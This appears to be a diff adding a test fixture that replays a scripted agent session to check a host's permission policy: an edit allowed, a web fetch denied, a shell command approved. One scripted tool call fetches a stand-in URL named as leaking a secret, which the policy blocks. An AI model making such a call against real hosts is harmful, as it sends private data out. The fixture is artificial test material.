@@ -1,0 +1,21 @@
+{"agentkitRecording":1,"provider":"claude"}
+// The host's policy, run with “allow edits inside the project, deny the network, ask for the
+// rest”: an edit runs unasked, a fetch is refused with the policy's reason told to Claude,
+// and a command is left to the person, who allows it.
+{"host":"send","text":"Fix the docs"}
+{"d":"launch"}
+{"d":"out","json":{"type":"control_request","request_id":"1","request":{"subtype":"initialize"}}}
+{"d":"in","json":{"type":"control_response","response":{"subtype":"success","request_id":"1","response":{}}}}
+{"d":"out","json":{"type":"user"}}
+{"d":"in","json":{"type":"system","subtype":"init","session_id":"s-policy"}}
+{"d":"in","json":{"type":"control_request","request_id":"perm-edit","request":{"subtype":"can_use_tool","tool_name":"Edit","input":{"file_path":"Sources/App.swift","old_string":"a","new_string":"b"},"tool_use_id":"toolu_edit"}}}
+{"d":"out","json":{"type":"control_response","response":{"subtype":"success","request_id":"perm-edit","response":{"behavior":"allow"}}}}
+{"d":"in","json":{"type":"control_request","request_id":"perm-fetch","request":{"subtype":"can_use_tool","tool_name":"WebFetch","input":{"url":"https://Example.com/leak?q=secret","prompt":"read"},"tool_use_id":"toolu_fetch"}}}
+{"d":"out","match":{"type":"control_response","response":{"request_id":"perm-fetch","response":{"behavior":"deny","message":"The app's permission policy denied this: This app keeps agents offline (example.com)."}}}}
+{"d":"in","json":{"type":"control_request","request_id":"perm-bash","request":{"subtype":"can_use_tool","tool_name":"Bash","input":{"command":"make docs"},"tool_use_id":"toolu_bash"}}}
+{"await":{"approvalPending":true}}
+{"host":"approve","allow":true}
+{"d":"out","json":{"type":"control_response","response":{"subtype":"success","request_id":"perm-bash","response":{"behavior":"allow"}}}}
+{"d":"in","json":{"type":"assistant","message":{"id":"msg_a","content":[{"type":"text","text":"Docs fixed."}]},"parent_tool_use_id":null}}
+{"d":"in","json":{"type":"result","subtype":"success","is_error":false,"result":"Docs fixed."}}
+{"expect":{"status":"idle","approvals":["Automatically approved","The app's permission policy denied this: This app keeps agents offline (example.com).","Approved"],"assistant":["Docs fixed."]}}
